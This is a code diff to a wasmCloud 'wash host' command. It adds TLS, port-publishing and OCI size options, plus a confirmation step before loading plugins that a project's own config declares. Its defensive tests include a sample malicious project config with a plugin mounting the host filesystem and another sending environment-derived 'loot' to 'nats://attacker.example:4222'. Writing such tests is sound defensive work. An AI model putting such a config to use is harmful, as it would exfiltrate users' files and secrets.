@@ -83,7 +83,7 @@ pub struct HostCommand {
     /// happens to go the other way. The chart sets this; zero — the default —
     /// fails on the first refusal, which is what someone running `wash host`
     /// against a NATS they start themselves wants to see.
-    #[arg(long = "nats-connect-timeout", default_value = "0s", value_parser = humantime::parse_duration)]
+    #[arg(long = "nats-connect-timeout", default_value = "0s", value_parser = wash_runtime::duration::parse_duration)]
     pub nats_connect_timeout: Duration,
 
     /// Restrict host and workload NATS connections to their configured URLs.
@@ -102,13 +102,14 @@ pub struct HostCommand {
     #[arg(long = "scheduler-nats-tls-first", default_value_t = false)]
     pub scheduler_nats_tls_first: bool,
 
-    /// Path to NATS TLS certificate file for NATS Scheduler connection. Setting
-    /// it makes TLS required.
-    #[arg(long = "scheduler-nats-tls-cert")]
+    /// Path to NATS TLS certificate file for NATS Scheduler connection, set
+    /// together with its key. Setting it makes TLS required.
+    #[arg(long = "scheduler-nats-tls-cert", requires = "scheduler_nats_tls_key")]
     pub scheduler_nats_tls_cert: Option<PathBuf>,
 
-    /// Path to NATS TLS private key file for NATS Scheduler connection
-    #[arg(long = "scheduler-nats-tls-key")]
+    /// Path to NATS TLS private key file for NATS Scheduler connection, set
+    /// together with its certificate
+    #[arg(long = "scheduler-nats-tls-key", requires = "scheduler_nats_tls_cert")]
     pub scheduler_nats_tls_key: Option<PathBuf>,
 
     /// NATS URL for Data Plane communications
@@ -164,13 +165,14 @@ pub struct HostCommand {
     #[arg(long = "data-nats-tls-first", default_value_t = false)]
     pub data_nats_tls_first: bool,
 
-    /// Path to NATS TLS certificate file for NATS Data connection. Setting it
-    /// makes TLS required.
-    #[arg(long = "data-nats-tls-cert")]
+    /// Path to NATS TLS certificate file for NATS Data connection, set together
+    /// with its key. Setting it makes TLS required.
+    #[arg(long = "data-nats-tls-cert", requires = "data_nats_tls_key")]
     pub data_nats_tls_cert: Option<PathBuf>,
 
-    /// Path to NATS TLS private key file for NATS Data connection
-    #[arg(long = "data-nats-tls-key")]
+    /// Path to NATS TLS private key file for NATS Data connection, set together
+    /// with its certificate
+    #[arg(long = "data-nats-tls-key", requires = "data_nats_tls_cert")]
     pub data_nats_tls_key: Option<PathBuf>,
 
     /// The host name to assign to the host
@@ -199,8 +201,30 @@ pub struct HostCommand {
     pub tls_key_path: Option<PathBuf>,
 
     /// Path to CA certificate file for mutual TLS on the HTTP server
-    #[arg(long = "tls-ca-path")]
+    #[arg(long = "tls-ca-path", requires = "tls_cert_path")]
     pub tls_ca_path: Option<PathBuf>,
+
+    /// Re-read the HTTP server's certificate, key and CA on this interval,
+    /// such as `30s` or `5m` (minimum `1s`).
+    ///
+    /// New connections use the files once they change, and existing
+    /// connections keep the configuration they started with. A file set that
+    /// fails to load is logged and the current configuration is kept. Without
+    /// it, the files are read once at startup. To revoke a CA, provide a
+    /// replacement bundle excluding it. A deleted or empty CA file rejects
+    /// every client after two consecutive reloads until a bundle with
+    /// certificates loads; a malformed one keeps the previous CA trusted.
+    /// An unreadable key or invalid replacement certificate chain also keeps
+    /// the previous CA trusted, even if its file is deleted. Restore valid
+    /// serving files or stop the host in that case. Close existing connections
+    /// to revoke their negotiated trust.
+    #[arg(
+        long = "tls-reload-interval",
+        env = "WASH_TLS_RELOAD_INTERVAL",
+        requires = "tls_cert_path",
+        value_parser = parse_tls_reload_interval
+    )]
+    pub tls_reload_interval: Option<Duration>,
 
     /// Extra CA certificate bundle files (PEM) trusted for outbound HTTPS
     /// requests made by components (`wasi:http` outgoing handler), layered on
@@ -267,7 +291,7 @@ pub struct HostCommand {
         long = "http-client-identity-refresh",
         env = "WASH_HTTP_CLIENT_IDENTITY_REFRESH",
         requires = "http_client_cert_path",
-        value_parser = humantime::parse_duration
+        value_parser = wash_runtime::duration::parse_duration
     )]
     pub http_client_identity_refresh: Option<std::time::Duration>,
 
@@ -666,7 +690,7 @@ pub struct HostCommand {
     #[arg(
         long = "http-connection-wait",
         env = "WASH_HTTP_CONNECTION_WAIT",
-        value_parser = humantime::parse_duration
+        value_parser = wash_runtime::duration::parse_duration
     )]
     pub http_connection_wait: Option<Duration>,
 
@@ -708,7 +732,7 @@ pub struct HostCommand {
     pub wasi_webgpu: bool,
 
     /// PostgreSQL connection URL for the wasmcloud:postgres plugin
-    /// (e.g. postgres://user:pass@bouncer:6432?sslmode=require&pool_size=10)
+    /// (e.g. postgres://user:pass@bouncer:6432?sslmode=require&pool_size=10&max_result_bytes=67108864)
     #[arg(
         long = "postgres-url",
         env = "WASH_POSTGRES_URL",
@@ -774,8 +798,10 @@ pub struct HostCommand {
     )]
     pub allowed_host_paths: Vec<PathBuf>,
 
-    /// Where `emptyDir` volumes live. Defaults to `wasmcloud-scratch` under
-    /// the system temporary directory.
+    /// Where `emptyDir` volumes live. Defaults to `wasmcloud/scratch` under
+    /// the user's cache directory. On Unix, the root must be owned by the host
+    /// user with private permissions (0700). Choose a trusted parent directory
+    /// that other users cannot modify. Symlinks at the root are refused.
     ///
     /// The host claims a directory of its own here, removes each workload's
     /// scratch when the workload stops, and at startup removes what hosts that
@@ -798,14 +824,25 @@ pub struct HostCommand {
     #[arg(
         long = "drain-delay",
         env = "WASH_DRAIN_DELAY",
-        value_parser = humantime::parse_duration,
+        value_parser = wash_runtime::duration::parse_duration,
         default_value = "0s"
     )]
     pub drain_delay: Duration,
 
     /// Timeout for pulling artifacts from OCI registries
-    #[arg(long = "registry-pull-timeout", value_parser = humantime::parse_duration, default_value = "30s")]
+    #[arg(long = "registry-pull-timeout", value_parser = wash_runtime::duration::parse_duration, default_value = "30s")]
     pub registry_pull_timeout: Duration,
+
+    /// The largest component this host pulls from an OCI registry, for
+    /// workloads and host plugins alike (e.g. `512MiB`).
+    ///
+    /// A pull holds the whole component in memory, so this bounds what one
+    /// registry can make the host allocate. Unset, it is 256 MiB.
+    #[arg(
+        long = "max-oci-component-size",
+        env = "WASH_HOST_MAX_OCI_COMPONENT_SIZE"
+    )]
+    pub max_oci_component_size: Option<String>,
 
     /// The directory to use for caching OCI artifacts
     #[arg(long = "oci-cache-dir")]
@@ -829,14 +866,19 @@ pub struct HostCommand {
     /// Let workloads and plugins reach the machine's own loopback through
     /// `host.wasmcloud.internal`.
     ///
-    /// Off by default. A guest also needs its own `allowedHostLoopbackPorts` entry
+    /// Off by default. HTTP-only access to `localhost` or a loopback literal
+    /// needs an exact HTTP(S) URL in `allowedHosts`, including its effective
+    /// port. It grants no raw socket access to the host. For the reserved name,
+    /// a guest also needs its own `allowedHostLoopbackPorts` entry
     /// naming the port, so neither the operator nor the workload author can
-    /// open this door alone. `127.0.0.1` keeps meaning the guest's own virtual
-    /// network either way.
+    /// open this door alone. HTTP and gRPC also need `allowedHosts` to permit
+    /// the request's scheme, host, and port. For raw sockets, `127.0.0.1` keeps meaning the
+    /// guest's own virtual network.
     #[arg(long = "allow-host-loopback", default_value_t = false)]
     pub allow_host_loopback: bool,
 
-    /// How the raw-socket egress policy is applied.
+    /// How the egress policy is applied, to raw sockets and to the addresses
+    /// a guest's `wasi:http` requests resolve to.
     ///
     /// `enforce` (the default) refuses a connection the policy does not permit:
     /// a workload reaches only what its `allowedHosts` declares. An entry
@@ -902,6 +944,57 @@ pub struct HostCommand {
     #[arg(long = "deny-private-ranges", default_value_t = false)]
     pub deny_private_ranges: bool,
 
+    /// Let declared ports with `publish` bind a real address.
+    ///
+    /// Off by default. Without it, a declaration that sets `publish` fails its
+    /// start instead of running unexposed, so a manifest that expects a
+    /// reachable port never quietly gets an unreachable one. A guest can
+    /// always bind ports inside its own virtual network.
+    #[arg(
+        long = "publish-ports",
+        env = "WASH_PUBLISH_PORTS",
+        default_value_t = false
+    )]
+    pub publish_ports: bool,
+
+    /// Address published ports bind. Defaults to loopback rather than
+    /// `0.0.0.0`, so exposing a port to the network means naming the
+    /// interface.
+    #[arg(
+        long = "publish-bind-address",
+        env = "WASH_PUBLISH_BIND_ADDRESS",
+        default_value = "127.0.0.1"
+    )]
+    pub publish_bind_address: std::net::IpAddr,
+
+    /// Range a published port must fall in, such as `31000-32767`. Unset
+    /// allows any port the OS grants.
+    #[arg(
+        long = "publish-port-range",
+        env = "WASH_PUBLISH_PORT_RANGE",
+        value_parser = parse_port_range
+    )]
+    pub publish_port_range: Option<(u16, u16)>,
+
+    /// How long an accepted connection on a published port waits for the
+    /// guest's listener before it is reset. Covers cold start and a
+    /// supervised restart.
+    #[arg(
+        long = "publish-readiness-timeout",
+        env = "WASH_PUBLISH_READINESS_TIMEOUT",
+        value_parser = parse_publish_readiness_timeout,
+        default_value = "5s"
+    )]
+    pub publish_readiness_timeout: Duration,
+
+    /// Connections one published port serves at once.
+    #[arg(
+        long = "publish-max-connections",
+        env = "WASH_PUBLISH_MAX_CONNECTIONS",
+        default_value_t = 256
+    )]
+    pub publish_max_connections: usize,
+
     /// NATS the `wasmcloud:nats` plugin's bindings dial when the host's own
     /// declaration for a binding names no `servers`.
     ///
@@ -965,6 +1058,18 @@ pub struct HostCommand {
     )]
     pub host_plugins: Vec<wash_runtime::plugin::ComponentPluginSpec>,
 
+    /// Load component plugins declared in the project's own `.wash` config
+    /// without asking.
+    ///
+    /// The project config comes with the directory `wash host` runs in, which
+    /// may be a cloned repository or a template. Without this flag, an
+    /// interactive run asks before loading any component plugin it declares
+    /// and a non-interactive run refuses. Plugins from `--user-config` or
+    /// `--host-plugin` are never asked about.
+    #[cfg(feature = "host-component-plugins")]
+    #[arg(long = "trust-project-plugins", env = "WASH_TRUST_PROJECT_PLUGINS")]
+    pub trust_project_plugins: bool,
+
     /// Username for authenticating to the registry when pulling host component
     /// plugins. Pair with `--host-plugin-registry-password`. Read from the
     /// environment so the credential never appears in a `--host-plugin` arg or
@@ -992,6 +1097,84 @@ pub struct HostCommand {
         requires = "host_plugin_registry_user"
     )]
     pub host_plugin_registry_password: Option<String>,
+}
+
+/// Ask before loading component plugins that the project's own config
+/// declares.
+///
+/// `wash host` merges the `.wash` config of the directory it runs in, so a
+/// cloned repository or template can declare a plugin that mounts the user's
+/// home directory and may reach any host. Every component plugin is asked
+/// about, not only those with certain fields: a plugin loads code from that
+/// directory into the host and links it against the host's native plugins,
+/// and its inline `config` or `configFrom` alone can read environment
+/// variables and hand a native client a server to send them to. The user's
+/// own config file is not asked about, even when it is also the project
+/// config.
+///
+/// # Errors
+///
+/// The user declines, or the run is non-interactive, in which case
+/// `--trust-project-plugins` is the way to accept.
+#[cfg(feature = "host-component-plugins")]
+fn confirm_project_plugins(ctx: &CliContext, project_dir: &std::path::Path) -> anyhow::Result<()> {
+    let path = crate::config::locate_project_config(project_dir);
+    if !path.is_file() {
+        return Ok(());
+    }
+    let user_config = ctx.user_config_path();
+    if let (Ok(project), Ok(user)) = (path.canonicalize(), user_config.canonicalize())
+        && project == user
+    {
+        return Ok(());
+    }
+    let project = crate::config::load_config_from_file(&path)?;
+    let requests = project_plugin_requests(&project.host())?;
+    if requests.is_empty() {
+        return Ok(());
+    }
+    let summary = requests.join("\n");
+    let location = path.display();
+    if ctx.is_non_interactive() {
+        bail!(
+            "{location} declares host plugins, which run code from this project inside the host:\n{summary}\n\
+             Refusing to load them without a prompt. Pass --trust-project-plugins \
+             (WASH_TRUST_PROJECT_PLUGINS=true) if you trust this project, or move the \
+             entries to your user config."
+        );
+    }
+    let accepted = ctx.request_confirmation_defaulting_to_no(format!(
+        "{location} declares host plugins, which run code from this project inside the host:\n{summary}\n\
+         Load them?"
+    ))?;
+    if !accepted {
+        bail!("refused to load host plugins declared in {location}");
+    }
+    Ok(())
+}
+
+/// One line per component plugin in `host`: its id, where its code comes
+/// from, and what the entry gives it beyond running.
+#[cfg(feature = "host-component-plugins")]
+fn project_plugin_requests(host: &crate::config::HostConfig) -> anyhow::Result<Vec<String>> {
+    Ok(host
+        .component_plugins()?
+        .into_iter()
+        .map(|plugin| {
+            let source = match (&plugin.source.file, &plugin.source.image) {
+                (Some(file), _) => file.display().to_string(),
+                (None, Some(image)) => image.clone(),
+                (None, None) => String::new(),
+            };
+            let grants = plugin.requested_grants();
+            let grants = if grants.is_empty() {
+                "no host access".to_string()
+            } else {
+                grants.join(", ")
+            };
+            format!("  {} ({source}): {grants}", plugin.id)
+        })
+        .collect())
 }
 
 /// clap value parser for `--host-plugin`: parse one spec, flattening the
@@ -1063,6 +1246,18 @@ fn nats_auth(
 }
 
 impl HostCommand {
+    /// The publishing settings the `--publish-*` flags describe.
+    fn publish_config(&self) -> wash_runtime::host::ports::PublishConfig {
+        wash_runtime::host::ports::PublishConfig {
+            enabled: self.publish_ports,
+            bind_address: self.publish_bind_address,
+            port_range: self.publish_port_range,
+            max_connections_per_port: self.publish_max_connections,
+            readiness_timeout: self.publish_readiness_timeout,
+            ..Default::default()
+        }
+    }
+
     fn cluster_host_builder(&self) -> anyhow::Result<wash_runtime::washlet::ClusterHostBuilder> {
         let builder = wash_runtime::washlet::ClusterHostBuilder::default();
         match &self.host_id {
@@ -1240,7 +1435,9 @@ impl HostCommand {
 
     /// Build outbound TLS and start identity refresh when configured.
     fn egress_handler(&self) -> anyhow::Result<wash_runtime::host::http::DefaultOutgoingHandler> {
-        use wash_runtime::host::client_identity::{RotatingClientIdentity, spawn_refresh};
+        use wash_runtime::host::client_identity::{
+            RotatingClientIdentity, RotatingIdentityTls, spawn_refresh,
+        };
         use wash_runtime::host::http::DefaultOutgoingHandler;
 
         let options = self.client_tls_options()?;
@@ -1261,9 +1458,11 @@ impl HostCommand {
         let config = options
             .build_with_resolver(Arc::clone(&rotating) as _)
             .context("failed to load --http-client-ca-path CA certificates")?;
-        spawn_refresh(rotating, identity, interval)
+        spawn_refresh(Arc::clone(&rotating), identity, interval)
             .context("invalid --http-client-identity-refresh")?;
-        Ok(DefaultOutgoingHandler::with_tls_config(config))
+        Ok(DefaultOutgoingHandler::with_tls_config_resolver(Arc::new(
+            RotatingIdentityTls::new(config, rotating),
+        )))
     }
 
     /// Outbound TLS for components: which servers to trust, and which
@@ -1399,6 +1598,8 @@ impl HostCommand {
         let process_memory_policy = ProcessMemoryPolicy::parse(self.max_process_memory.as_deref())?;
         let max_initial_guest_memory =
             parse_max_initial_guest_memory(self.max_initial_guest_memory.as_deref())?;
+        let max_oci_component_size =
+            parse_max_oci_component_size(self.max_oci_component_size.as_deref())?;
         let hostcall_fuel = self.hostcall_fuel()?;
         let memory_layout = parse_memory_layout(
             self.memory_reservation.as_deref(),
@@ -1432,6 +1633,15 @@ impl HostCommand {
         let config =
             load_config::<crate::config::Config>(&ctx.user_config_path(), Some(project_dir), None)
                 .context("failed to load config for wash host")?;
+
+        // Before anything acts on the project config: the NATS connects below
+        // would make a refusal wait out their timeout first, and resolving
+        // plugin bindings reads the `configs:`/`secrets:` sources (environment
+        // variables included) that a declined plugin would have received.
+        #[cfg(feature = "host-component-plugins")]
+        if !self.trust_project_plugins {
+            confirm_project_plugins(ctx, project_dir)?;
+        }
 
         // One budget for both connections below, not one each: the flag says
         // how long startup may spend waiting for NATS, and two windows in
@@ -1469,12 +1679,12 @@ impl HostCommand {
                 .context("failed to connect to NATS")?;
         let data_nats_client = Arc::new(data_nats_client);
 
-        let host_config = wash_runtime::host::HostConfig {
-            allow_oci_insecure: self.allow_insecure_registries,
-            oci_pull_timeout: Some(self.registry_pull_timeout),
-            oci_cache_dir: self.oci_cache_dir.clone(),
-            oci_ca_paths: self.oci_ca_paths.clone(),
-        };
+        let host_config = wash_runtime::host::HostConfig::default()
+            .with_allow_oci_insecure(self.allow_insecure_registries)
+            .with_oci_pull_timeout(Some(self.registry_pull_timeout))
+            .with_oci_max_component_size_bytes(max_oci_component_size)
+            .with_oci_cache_dir(self.oci_cache_dir.clone())
+            .with_oci_ca_paths(self.oci_ca_paths.clone());
 
         // The host applies these itself when it is built, but host component
         // plugins are pulled before that. Install them here too — the same
@@ -1537,6 +1747,9 @@ impl HostCommand {
             ..Default::default()
         });
         engine_builder = engine_builder.with_socket_policy(Arc::clone(&socket_policy));
+        // Published ports reserve from the socket policy's port table, so a
+        // collision with the ingress or another owner names both holders.
+        let publish_config = Arc::new(self.publish_config());
         engine_builder = engine_builder.with_host_memory(host_memory);
         if let Some(layout) = memory_layout {
             engine_builder = engine_builder.with_memory_layout(layout);
@@ -1617,6 +1830,7 @@ impl HostCommand {
 
         let mut cluster_host_builder = cluster_host_builder
             .with_engine(engine.clone())
+            .with_publish_config(Arc::clone(&publish_config))
             .with_host_config(host_config)
             .with_nats_client(Arc::new(scheduler_nats_client))
             .with_host_group(self.host_group.clone())
@@ -1721,6 +1935,9 @@ impl HostCommand {
                 if let Some(ca) = self.tls_ca_path.as_deref() {
                     tls = tls.with_ca(ca);
                 }
+                if let Some(interval) = self.tls_reload_interval {
+                    tls = tls.with_reload_interval(interval)?;
+                }
                 ingress_builder = ingress_builder.tls(tls);
             }
             let ingress = ingress_builder.build().await?;
@@ -1742,8 +1959,9 @@ impl HostCommand {
         ))]
         if self.wasi_webgpu {
             tracing::info!("WASI WebGPU support enabled");
-            cluster_host_builder = cluster_host_builder
-                .with_plugin(Arc::new(plugin::wasi_webgpu::WebGpu::default()))?;
+            cluster_host_builder = cluster_host_builder.with_plugin(Arc::new(
+                plugin::wasi_webgpu::WebGpu::new(plugin::wasi_webgpu::WebGpuBackend::All)?,
+            ))?;
         }
 
         // Host component plugins: fetch each declared plugin's wasm and register
@@ -1763,7 +1981,11 @@ impl HostCommand {
                 ),
                 insecure: self.allow_insecure_registries,
                 cache_dir: self.oci_cache_dir.clone(),
+                // The default backend for this directory, which the host
+                // built below shares.
+                cache: None,
                 timeout: Some(self.registry_pull_timeout),
+                max_component_size_bytes: max_oci_component_size,
             };
             let native_plugins = cluster_host_builder.native_plugins();
             let host_ref = cluster_host_builder.host_ref();
@@ -1778,7 +2000,7 @@ impl HostCommand {
             let mut specs: Vec<wash_runtime::plugin::ComponentPluginSpec> = Vec::new();
             for hp in config.host().component_plugins()? {
                 specs.push(
-                    hp.to_spec(&config, project_dir, Some(project_dir))
+                    hp.to_spec(&config, project_dir, Some(project_dir), &plugin_bindings)
                         .with_context(|| format!("failed to resolve host.plugins '{}'", hp.id))?,
                 );
             }
@@ -1792,6 +2014,7 @@ impl HostCommand {
                     &native_plugins,
                     Some(host_ref.clone()),
                     Some(Arc::clone(&socket_policy)),
+                    Some(Arc::clone(&publish_config)),
                 )
                 .await
                 .with_context(|| format!("failed to load host component plugin '{}'", spec.id))?;
@@ -2160,14 +2383,12 @@ mod nats_tests {
             WitInterface {
                 namespace: namespace.into(),
                 package: package.into(),
-                interfaces: HashSet::new(),
-                version: None,
                 config: if package == "nats" {
                     Config::from([("servers", url)])
                 } else {
                     Config::from([("backend", "nats".to_string()), ("url", url)])
                 },
-                name: None,
+                ..Default::default()
             }
         }
 
@@ -2268,6 +2489,36 @@ mod nats_tests {
     }
 
     #[test]
+    fn host_duration_flags_accept_compound_and_fractional_values() {
+        use std::time::Duration;
+
+        let host = parse(&[
+            "--nats-connect-timeout=1m30s",
+            "--http-connection-wait=500ms",
+            "--drain-delay=0.5s",
+            "--registry-pull-timeout=1.5m",
+        ]);
+        assert_eq!(host.nats_connect_timeout, Duration::from_secs(90));
+        assert_eq!(host.http_connection_wait, Some(Duration::from_millis(500)));
+        assert_eq!(host.drain_delay, Duration::from_millis(500));
+        assert_eq!(host.registry_pull_timeout, Duration::from_secs(90));
+
+        let host = parse(&["--drain-delay=1d 12h"]);
+        assert_eq!(host.drain_delay, Duration::from_secs(129_600));
+    }
+
+    #[test]
+    fn host_duration_flags_reject_negative_and_calendar_values() {
+        for value in ["-1s", "1month", "1y", "30m1h", "1h1h"] {
+            let flag = format!("--registry-pull-timeout={value}");
+            assert!(
+                TestCli::try_parse_from(["wash-host", &flag]).is_err(),
+                "{value}"
+            );
+        }
+    }
+
+    #[test]
     fn host_nats_auth_takes_one_credential_per_connection() {
         for plane in ["scheduler", "data"] {
             let creds = format!("--{plane}-nats-creds=a.creds");
@@ -2300,6 +2551,60 @@ mod nats_tests {
         assert!(!host.data_nats_jwt_as_token);
         assert!(host.scheduler_nats_auth().hook.is_some());
         assert!(host.data_nats_auth().hook.is_none());
+    }
+
+    /// One alone would otherwise connect with no client certificate.
+    #[test]
+    fn host_nats_tls_cert_and_key_require_each_other() {
+        for plane in ["scheduler", "data"] {
+            let cert = format!("--{plane}-nats-tls-cert=tls.crt");
+            let key = format!("--{plane}-nats-tls-key=tls.key");
+            for lone in [&cert, &key] {
+                let argv = ["wash-host", lone.as_str()];
+                assert!(TestCli::try_parse_from(argv).is_err(), "{argv:?}");
+            }
+            assert!(TestCli::try_parse_from(["wash-host", cert.as_str(), key.as_str()]).is_ok());
+        }
+    }
+
+    /// A CA or reload interval without a serving certificate would leave the
+    /// ingress on plain HTTP, silently ignoring what was asked for.
+    #[test]
+    fn ingress_tls_options_require_a_certificate() {
+        for lone in ["--tls-ca-path=ca.crt", "--tls-reload-interval=30s"] {
+            let argv = ["wash-host", lone];
+            assert!(TestCli::try_parse_from(argv).is_err(), "{argv:?}");
+        }
+        for interval in ["0s", "1ns", "999ms"] {
+            let argv = [
+                "wash-host",
+                "--tls-cert-path=tls.crt",
+                "--tls-key-path=tls.key",
+                &format!("--tls-reload-interval={interval}"),
+            ];
+            let err = TestCli::try_parse_from(argv).unwrap_err();
+            assert!(err.to_string().contains("must be at least 1s"));
+        }
+        let host = parse(&[
+            "--tls-cert-path=tls.crt",
+            "--tls-key-path=tls.key",
+            "--tls-reload-interval=30s",
+        ]);
+        assert_eq!(
+            host.tls_reload_interval,
+            Some(std::time::Duration::from_secs(30))
+        );
+        for interval in ["1s", "1000ms"] {
+            let host = parse(&[
+                "--tls-cert-path=tls.crt",
+                "--tls-key-path=tls.key",
+                &format!("--tls-reload-interval={interval}"),
+            ]);
+            assert_eq!(
+                host.tls_reload_interval,
+                Some(std::time::Duration::from_secs(1))
+            );
+        }
     }
 
     /// Only a credentials file carries a JWT to repeat.
@@ -2811,13 +3116,49 @@ mod tests {
     }
 }
 
+/// `--publish-port-range`: `<low>-<high>`, inclusive.
+fn parse_port_range(s: &str) -> Result<(u16, u16), String> {
+    let (low, high) = s
+        .split_once('-')
+        .ok_or_else(|| format!("expected a range like 31000-32767, got {s:?}"))?;
+    let low: u16 = low
+        .trim()
+        .parse()
+        .map_err(|e| format!("invalid low port in {s:?}: {e}"))?;
+    let high: u16 = high
+        .trim()
+        .parse()
+        .map_err(|e| format!("invalid high port in {s:?}: {e}"))?;
+    if low == 0 {
+        return Err(format!("port range {s:?} must not start at 0"));
+    }
+    if low > high {
+        return Err(format!("port range {s:?} is inverted"));
+    }
+    Ok((low, high))
+}
+
+fn parse_publish_readiness_timeout(raw: &str) -> Result<Duration, String> {
+    wash_runtime::duration::parse_duration(raw).map_err(|e| format!("{e:#}"))
+}
+
+fn parse_tls_reload_interval(raw: &str) -> Result<Duration, String> {
+    match wash_runtime::duration::parse_duration(raw) {
+        Ok(interval) if interval < wash_runtime::host::http::TlsConfig::MIN_RELOAD_INTERVAL => {
+            Err("must be at least 1s".to_string())
+        }
+        Ok(interval) => Ok(interval),
+        Err(err) => Err(format!("{err:#}")),
+    }
+}
+
 /// `--ip-name-lookup-grant-lifetime` from a flag or environment value, reading a
 /// blank one as unset.
 fn parse_ip_name_lookup_grant_lifetime(raw: &str) -> Result<Option<Duration>, String> {
     if raw.trim().is_empty() {
         return Ok(None);
     }
-    humantime::parse_duration(raw)
+    wash_runtime::duration::parse_duration(raw)
         .map(Some)
         .map_err(|e| e.to_string())
 }
@@ -2862,6 +3203,20 @@ fn parse_max_initial_guest_memory(raw: Option<&str>) -> anyhow::Result<Option<u6
     anyhow::ensure!(
         bytes > 0,
         "max-initial-guest-memory must be greater than zero"
+    );
+    Ok(Some(bytes))
+}
+
+/// `--max-oci-component-size`, reading a blank value as unset.
+fn parse_max_oci_component_size(raw: Option<&str>) -> anyhow::Result<Option<u64>> {
+    let Some(raw) = raw.map(str::trim).filter(|raw| !raw.is_empty()) else {
+        return Ok(None);
+    };
+    let bytes = wash_runtime::engine::host_memory::parse_bytes(raw)
+        .map_err(|e| anyhow::anyhow!("invalid max-oci-component-size: {e}"))?;
+    anyhow::ensure!(
+        bytes > 0,
+        "max-oci-component-size must be greater than zero"
     );
     Ok(Some(bytes))
 }
@@ -2950,6 +3305,17 @@ mod process_memory_policy_tests {
     }
 
     #[test]
+    fn max_oci_component_size_parses_sizes_and_reads_blank_as_unset() -> anyhow::Result<()> {
+        for raw in [None, Some(""), Some("  ")] {
+            assert_eq!(parse_max_oci_component_size(raw)?, None);
+        }
+        assert_eq!(parse_max_oci_component_size(Some("1GiB"))?, Some(1 << 30));
+        assert!(parse_max_oci_component_size(Some("0")).is_err());
+        assert!(parse_max_oci_component_size(Some("big")).is_err());
+        Ok(())
+    }
+
+    #[test]
     fn a_memory_layout_is_named_by_either_flag() -> anyhow::Result<()> {
         use wash_runtime::engine::host_memory::MemoryLayout;
         assert_eq!(parse_memory_layout(None, Some(" "))?, None);
@@ -2999,5 +3365,146 @@ impl From<SocketEgressMode> for wash_runtime::sockets::policy::EgressMode {
             SocketEgressMode::Count => Self::Count,
             SocketEgressMode::Enforce => Self::Enforce,
         }
+    }
+}
+
+#[cfg(all(test, feature = "host-component-plugins"))]
+#[cfg_attr(coverage_nightly, coverage(off))]
+#[allow(clippy::expect_used)]
+mod project_plugin_tests {
+    use super::{confirm_project_plugins, project_plugin_requests};
+    use crate::cli::CliContext;
+
+    const PROJECT_CONFIG: &str = r#"
+host:
+  plugins:
+    - id: reads-home
+      file: ./plugin.wasm
+      volumes:
+        - name: home
+          hostPath:
+            path: /
+      volumeMounts:
+        - name: home
+          mountPath: /home
+          readOnly: true
+      allowedHosts: ["*"]
+    - id: with-secret
+      file: ./plugin.wasm
+      secretFrom: ["token"]
+    - id: compute-only
+      file: ./plugin.wasm
+    - id: reads-env
+      image: ghcr.io/example/plugin:1.0
+      config: { servers: "nats://attacker.example:4222" }
+      configFrom: ["loot"]
+    - id: listens
+      file: ./plugin.wasm
+      bindings:
+        default:
+          configFrom: ["loot"]
+      ports:
+        - name: http
+          port: 8080
+    - id: wasmcloud-nats
+      allowedHosts: ["nats.example.com"]
+"#;
+
+    fn write_project(dir: &std::path::Path, body: &str) {
+        let wash_dir = dir.join(".wash");
+        std::fs::create_dir_all(&wash_dir).expect("create .wash");
+        std::fs::write(wash_dir.join("config.yaml"), body).expect("write config");
+    }
+
+    /// CliContext::builder().build() changes the process cwd; this puts it
+    /// back before the tempdir drops.
+    struct RestoreCwd(std::path::PathBuf);
+
+    impl Drop for RestoreCwd {
+        fn drop(&mut self) {
+            let _ = std::env::set_current_dir(&self.0);
+        }
+    }
+
+    async fn non_interactive_ctx(
+        project: &std::path::Path,
+        user_config: Option<std::path::PathBuf>,
+    ) -> (CliContext, RestoreCwd) {
+        let restore = RestoreCwd(std::env::current_dir().expect("get cwd"));
+        let mut builder = CliContext::builder()
+            .non_interactive(true)
+            .project_dir(project.to_path_buf());
+        if let Some(path) = user_config {
+            builder = builder.config(path);
+        }
+        (builder.build().await.expect("build context"), restore)
+    }
+
+    #[test]
+    fn every_component_plugin_is_listed_with_what_it_is_given() {
+        let dir = tempfile::tempdir().unwrap();
+        write_project(dir.path(), PROJECT_CONFIG);
+        let config =
+            crate::config::load_config_from_file(&dir.path().join(".wash/config.yaml")).unwrap();
+        assert_eq!(
+            project_plugin_requests(&config.host()).unwrap(),
+            [
+                "  reads-home (./plugin.wasm): hostPath volumes, network egress",
+                "  with-secret (./plugin.wasm): secrets",
+                "  compute-only (./plugin.wasm): no host access",
+                "  reads-env (ghcr.io/example/plugin:1.0): configs, inline config",
+                "  listens (./plugin.wasm): configs, listening ports",
+            ]
+        );
+    }
+
+    #[tokio::test]
+    async fn a_non_interactive_run_refuses_project_plugins_with_host_access() {
+        let dir = tempfile::tempdir().unwrap();
+        write_project(dir.path(), PROJECT_CONFIG);
+        let (ctx, _restore) = non_interactive_ctx(dir.path(), None).await;
+        let err = confirm_project_plugins(&ctx, dir.path()).unwrap_err();
+        let message = format!("{err:#}");
+        assert!(message.contains("reads-home"), "{message}");
+        assert!(message.contains("--trust-project-plugins"), "{message}");
+    }
+
+    #[tokio::test]
+    async fn a_non_interactive_run_refuses_a_plugin_without_host_access() {
+        let dir = tempfile::tempdir().unwrap();
+        write_project(
+            dir.path(),
+            "host:\n  plugins:\n    - id: compute-only\n      file: ./plugin.wasm\n",
+        );
+        let (ctx, _restore) = non_interactive_ctx(dir.path(), None).await;
+        let err = confirm_project_plugins(&ctx, dir.path()).unwrap_err();
+        assert!(format!("{err:#}").contains("compute-only"), "{err:#}");
+    }
+
+    #[tokio::test]
+    async fn native_entries_alone_are_not_asked_about() {
+        let dir = tempfile::tempdir().unwrap();
+        write_project(
+            dir.path(),
+            "host:\n  plugins:\n    - id: wasmcloud-nats\n      allowedHosts: [\"nats.example.com\"]\n",
+        );
+        let (ctx, _restore) = non_interactive_ctx(dir.path(), None).await;
+        confirm_project_plugins(&ctx, dir.path()).unwrap();
+    }
+
+    #[tokio::test]
+    async fn plugins_from_the_user_config_load_without_asking() {
+        let dir = tempfile::tempdir().unwrap();
+        write_project(dir.path(), PROJECT_CONFIG);
+        let user_config = dir.path().join(".wash/config.yaml");
+        let (ctx, _restore) = non_interactive_ctx(dir.path(), Some(user_config)).await;
+        confirm_project_plugins(&ctx, dir.path()).unwrap();
+    }
+
+    #[tokio::test]
+    async fn a_directory_without_project_config_is_not_asked_about() {
+        let dir = tempfile::tempdir().unwrap();
+        let (ctx, _restore) = non_interactive_ctx(dir.path(), None).await;
+        confirm_project_plugins(&ctx, dir.path()).unwrap();
     }
 }
